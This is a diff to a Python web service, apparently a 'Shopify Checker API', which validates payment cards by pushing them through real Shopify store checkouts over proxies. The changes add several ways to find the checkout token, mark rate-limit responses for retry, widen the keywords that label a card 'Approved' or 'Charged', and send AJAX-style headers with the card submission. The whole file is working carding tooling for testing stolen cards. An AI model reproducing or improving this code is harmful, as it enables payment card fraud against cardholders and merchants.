@@ -89,13 +89,14 @@ def build_opener(proxy_str=None):
     return urllib.request.build_opener(*handlers)
 
 
-def req(opener, url, method='GET', data=None, headers=None, timeout=None):
+def req(opener, url, method='GET', data=None, headers=None, timeout=None, return_url=False):
     timeout = timeout or TIMEOUT
     h = {
         'User-Agent': USER_AGENT,
         'Accept': 'application/json, text/html, */*',
         'Accept-Language': 'en-US,en;q=0.9',
         'Accept-Encoding': 'gzip, deflate',
+        'Connection': 'keep-alive',
     }
     if headers:
         h.update(headers)
@@ -117,7 +118,10 @@ def req(opener, url, method='GET', data=None, headers=None, timeout=None):
                     raw = gzip.decompress(raw)
                 except:
                     pass
-            return resp.status, raw.decode('utf-8', errors='ignore')
+            text = raw.decode('utf-8', errors='ignore')
+            if return_url:
+                return resp.status, text, resp.geturl()
+            return resp.status, text
     except urllib.error.HTTPError as e:
         raw = e.read()
         try:
@@ -125,9 +129,47 @@ def req(opener, url, method='GET', data=None, headers=None, timeout=None):
                 raw = gzip.decompress(raw)
         except:
             pass
-        return e.code, raw.decode('utf-8', errors='ignore')
+        text = raw.decode('utf-8', errors='ignore')
+        if return_url:
+            return e.code, text, url
+        return e.code, text
     except Exception as e:
+        if return_url:
+            return 0, f'ERROR: {str(e)}', url
         return 0, f'ERROR: {str(e)}'
+
+
+def extract_checkout_token_from_html(html):
+    patterns = [
+        r'"checkout_token"\s*:\s*"([^"]+)"',
+        r'"checkout_id"\s*:\s*"([^"]+)"',
+        r'data-checkout-token="([^"]+)"',
+        r'name="checkout_token"[^>]*value="([^"]+)"',
+        r'value="([^"]+)"[^>]*name="checkout_token"',
+        r'"token"\s*:\s*"([a-f0-9]{32})"',
+        r'/checkouts/([a-f0-9]{32})',
+        r'/checkouts/([A-Za-z0-9_-]{20,})',
+    ]
+    for pat in patterns:
+        m = re.search(pat, html)
+        if m:
+            return m.group(1)
+    return None
+
+
+def extract_token_from_url(url):
+    if not url:
+        return None
+    patterns = [
+        r'/checkouts/([a-f0-9]{32})',
+        r'/checkouts/([A-Za-z0-9_-]{20,})',
+        r'/checkout/([a-f0-9]{32})',
+    ]
+    for pat in patterns:
+        m = re.search(pat, url)
+        if m:
+            return m.group(1)
+    return None
 
 
 def check_shopify(card_str, site, proxy_str):
@@ -146,19 +188,15 @@ def check_shopify(card_str, site, proxy_str):
     timings = {}
     opener = build_opener(proxy)
 
-    # 1. Products
+    # ═══ 1. Products
     t = time.time()
     st, txt = req(opener, f"{site}/products.json?limit=5")
     timings['products'] = round(time.time() - t, 2)
 
     if st == 0:
-        return {
-            'status': 'Dead',
-            'Response': f'Step 1 network error ({timings["products"]}s): {txt[:150]}',
-            'Price': '-', 'Gate': 'shopiii', 'step': 'products',
-            'timings': timings, 'proxy_used': bool(proxy)
-        }
-
+        return {'status': 'Site Error', 'Response': f'Products network error: {txt[:150]}', 'Price': '-', 'Gate': 'shopiii', 'step': 'products', 'timings': timings, 'retry': True}
+    if st == 429:
+        return {'status': 'Site Error', 'Response': 'Products HTTP 429', 'Price': '-', 'Gate': 'shopiii', 'step': 'products', 'timings': timings, 'retry': True}
     if st != 200:
         return {'status': 'Dead', 'Response': f'Products HTTP {st}', 'Price': '-', 'Gate': 'shopiii', 'step': 'products', 'timings': timings}
 
@@ -174,43 +212,90 @@ def check_shopify(card_str, site, proxy_str):
     vid = variant.get('id')
     price = str(variant.get('price', '-'))
 
-    # 2. Cart
+    # ═══ 2. Add to cart
     t = time.time()
-    st, txt = req(opener, f"{site}/cart/add.js", method='POST', data={'id': vid, 'quantity': 1})
+    st, txt = req(opener, f"{site}/cart/add.js", method='POST',
+                  data={'id': vid, 'quantity': 1, 'form_type': 'product'})
     timings['cart'] = round(time.time() - t, 2)
 
     if st == 0:
-        return {'status': 'Dead', 'Response': f'Cart network error: {txt[:150]}', 'Price': price, 'Gate': 'shopiii', 'step': 'cart', 'timings': timings}
+        return {'status': 'Site Error', 'Response': f'Cart network error: {txt[:150]}', 'Price': price, 'Gate': 'shopiii', 'step': 'cart', 'timings': timings, 'retry': True}
+    if st == 429:
+        return {'status': 'Site Error', 'Response': 'Cart HTTP 429', 'Price': price, 'Gate': 'shopiii', 'step': 'cart', 'timings': timings, 'retry': True}
     if st not in (200, 201):
         return {'status': 'Dead', 'Response': f'Cart HTTP {st}', 'Price': price, 'Gate': 'shopiii', 'step': 'cart', 'timings': timings}
 
-    # 3. Checkout
+    # ═══ 3. Get cart token via /cart.js (NEW: token source!)
     t = time.time()
-    st, html = req(opener, f"{site}/checkout")
-    timings['checkout'] = round(time.time() - t, 2)
+    st, cart_js_txt = req(opener, f"{site}/cart.js")
+    timings['cart_js'] = round(time.time() - t, 2)
 
+    cart_token = None
+    if st == 200:
+        try:
+            cart_data = json.loads(cart_js_txt)
+            cart_token = cart_data.get('token')
+        except:
+            pass
+
+    # ═══ 4. Try /checkout with redirect tracking (to catch /checkouts/<token> redirect)
+    t = time.time()
+    st, html, final_url = req(opener, f"{site}/checkout", return_url=True)
+    timings['checkout_page'] = round(time.time() - t, 2)
+
+    if st == 429:
+        return {'status': 'Site Error', 'Response': 'Checkout HTTP 429', 'Price': price, 'Gate': 'shopiii', 'step': 'checkout', 'timings': timings, 'retry': True}
     if st == 0:
-        return {'status': 'Dead', 'Response': f'Checkout network error: {html[:150]}', 'Price': price, 'Gate': 'shopiii', 'step': 'checkout', 'timings': timings}
-    if st != 200:
-        return {'status': 'Dead', 'Response': f'Checkout HTTP {st}', 'Price': price, 'Gate': 'shopiii', 'step': 'checkout', 'timings': timings}
+        return {'status': 'Site Error', 'Response': f'Checkout network error: {html[:150]}', 'Price': price, 'Gate': 'shopiii', 'step': 'checkout', 'timings': timings, 'retry': True}
 
-    tok = re.search(r'"checkout_token"\s*:\s*"([^"]+)"', html) or re.search(r'/checkouts/([a-f0-9]{32})', html)
-    if not tok:
-        return {'status': 'Dead', 'Response': 'No checkout token', 'Price': price, 'Gate': 'shopiii', 'step': 'checkout', 'timings': timings}
-    token = tok.group(1)
+    # ═══ 5. Find checkout token from multiple sources
+    token = None
 
-    # 4. Payment page
+    # Priority 1: from final redirect URL (/checkouts/xxx)
+    token = extract_token_from_url(final_url)
+    if token:
+        timings['token_source'] = 'url'
+
+    # Priority 2: from HTML
+    if not token:
+        token = extract_checkout_token_from_html(html)
+        if token:
+            timings['token_source'] = 'html'
+
+    # Priority 3: cart.js token (usually identical to checkout token)
+    if not token and cart_token:
+        token = cart_token
+        timings['token_source'] = 'cart.js'
+
+    if not token:
+        return {
+            'status': 'Site Error',
+            'Response': 'No checkout token (cart may be empty or shop unusual)',
+            'Price': price,
+            'Gate': 'shopiii',
+            'step': 'checkout',
+            'timings': timings,
+            'final_url': final_url[:120] if final_url else '',
+            'retry': True
+        }
+
+    # ═══ 6. Get payment page
+    checkout_base = f"{site}/checkouts/{token}"
+
     t = time.time()
-    st, phtml = req(opener, f"https://checkout.shopify.com/{token}/payments")
+    st, phtml, p_final_url = req(opener, f"{checkout_base}/payment", return_url=True)
     timings['payment_page'] = round(time.time() - t, 2)
 
+    if st == 429:
+        return {'status': 'Site Error', 'Response': 'Payment page HTTP 429', 'Price': price, 'Gate': 'shopiii', 'step': 'payment_page', 'timings': timings, 'retry': True}
     if st == 0:
-        return {'status': 'Dead', 'Response': f'Payment page network error: {phtml[:150]}', 'Price': price, 'Gate': 'shopiii', 'step': 'payment_page', 'timings': timings}
+        return {'status': 'Site Error', 'Response': f'Payment page network error: {phtml[:150]}', 'Price': price, 'Gate': 'shopiii', 'step': 'payment_page', 'timings': timings, 'retry': True}
     if st != 200:
         return {'status': 'Dead', 'Response': f'Payment page HTTP {st}', 'Price': price, 'Gate': 'shopiii', 'step': 'payment_page', 'timings': timings}
 
-    # 5. Submit card
+    # ═══ 7. Submit card
     t = time.time()
+    submit_url = f"{checkout_base}/payment"
     payload = {
         "payment_method": {
             "credit_card": {
@@ -222,19 +307,34 @@ def check_shopify(card_str, site, proxy_str):
             }
         }
     }
-    st, resp_txt = req(opener, f"https://checkout.shopify.com/{token}/payment", method='POST', data=payload)
+    submit_headers = {
+        'Accept': 'application/json',
+        'Content-Type': 'application/json',
+        'X-Requested-With': 'XMLHttpRequest',
+        'Referer': checkout_base,
+        'Origin': site,
+    }
+    st, resp_txt = req(opener, submit_url, method='POST', data=payload, headers=submit_headers)
     timings['submit'] = round(time.time() - t, 2)
 
     if st == 0:
-        return {'status': 'Dead', 'Response': f'Submit network error: {resp_txt[:150]}', 'Price': price, 'Gate': 'shopiii', 'step': 'submit', 'timings': timings}
+        return {'status': 'Site Error', 'Response': f'Submit network error: {resp_txt[:150]}', 'Price': price, 'Gate': 'shopiii', 'step': 'submit', 'timings': timings, 'retry': True}
 
     low = resp_txt.lower()
 
-    if any(k in low for k in ['order completed', 'payment successful', 'thank you', 'processing']):
+    # Charged indicators
+    if any(k in low for k in ['order completed', 'payment successful', 'thank you', 'processing', 'complete']):
         return {'status': 'Charged', 'Response': 'Order Completed', 'Price': price, 'Gate': 'shopiii', 'step': 'complete', 'timings': timings}
 
-    for key in ['insufficient_funds', 'insufficient funds', 'invalid_cvv', 'incorrect_cvv',
-                'invalid_cvc', 'incorrect_cvc', 'incorrect_zip', 'incorrect zip']:
+    # Approved/Live indicators (card valid, bank responds)
+    for key in [
+        'insufficient_funds', 'insufficient funds',
+        'invalid_cvv', 'incorrect_cvv', 'invalid_cvc', 'incorrect_cvc',
+        'incorrect_zip', 'incorrect zip',
+        'do not honor', 'do_not_honor',
+        'card_declined', 'expired_card',
+        'authentication_failed', 'authentication_required'
+    ]:
         if key in low:
             return {'status': 'Approved', 'Response': key, 'Price': price, 'Gate': 'shopiii', 'step': 'submit', 'timings': timings}
 
@@ -248,24 +348,18 @@ def check_shopify(card_str, site, proxy_str):
 
 
 def test_site_health(site):
-    """Test if site is reachable DIRECTLY (no proxy)"""
     site = site.strip().rstrip('/')
     if not site.startswith('http'):
         site = 'https://' + site
-
     timings = {}
     opener = build_opener(None)
-
     t = time.time()
     st, txt = req(opener, f"{site}/products.json?limit=1", timeout=8)
     timings['products'] = round(time.time() - t, 2)
-
     if st == 0:
         return {'alive': False, 'error': txt, 'step': 'products', 'timings': timings, 'site': site}
-
     if st != 200:
         return {'alive': False, 'error': f'HTTP {st}', 'step': 'products', 'timings': timings, 'site': site}
-
     try:
         data = json.loads(txt)
         products = data.get('products', [])
@@ -282,24 +376,18 @@ def test_site_health(site):
 
 
 def test_proxy_health(proxy_str):
-    """Test if proxy is alive and working"""
     proxy = proxy_str.strip()
     if not proxy:
         return {'alive': False, 'error': 'Missing proxy'}
-
     timings = {}
     opener = build_opener(proxy)
-
     t = time.time()
     st, txt = req(opener, 'http://httpbin.org/ip', timeout=PROXY_TIMEOUT)
     timings['httpbin'] = round(time.time() - t, 2)
-
     if st == 0:
         return {'alive': False, 'error': f'Network: {txt}', 'timings': timings, 'proxy_preview': proxy[:60]}
-
     if st != 200:
         return {'alive': False, 'error': f'HTTP {st}', 'timings': timings, 'proxy_preview': proxy[:60]}
-
     try:
         ip_info = json.loads(txt)
         return {'alive': True, 'ip': ip_info.get('origin', 'N/A'), 'timings': timings, 'proxy_preview': proxy[:60]}
@@ -334,7 +422,6 @@ class handler(BaseHTTPRequestHandler):
             path = parsed.path.rstrip('/') or '/'
             qs = urllib.parse.parse_qs(parsed.query)
 
-            # Route: /test
             if path == '/test':
                 url = qs.get('url', [''])[0] or qs.get('site', [''])[0]
                 if not url:
@@ -343,7 +430,6 @@ class handler(BaseHTTPRequestHandler):
                 self._json(200, test_site_health(url))
                 return
 
-            # Route: /test-proxy
             if path == '/test-proxy':
                 proxy = qs.get('proxy', [''])[0]
                 if not proxy:
@@ -352,7 +438,6 @@ class handler(BaseHTTPRequestHandler):
                 self._json(200, test_proxy_health(proxy))
                 return
 
-            # Route: / — main check
             cc = qs.get('cc', [''])[0]
             url = qs.get('url', [''])[0] or qs.get('site', [''])[0]
             proxy = qs.get('proxy', [''])[0]
@@ -373,6 +458,7 @@ class handler(BaseHTTPRequestHandler):
                 self._json(200, {
                     'status': 'ok',
                     'message': 'Shopify Checker API is ALIVE',
+                    'version': 'v2-cart-token',
                     'endpoints': {
                         'check': '/?cc=...&url=...&proxy=...',
                         'test_site': '/test?url=...',
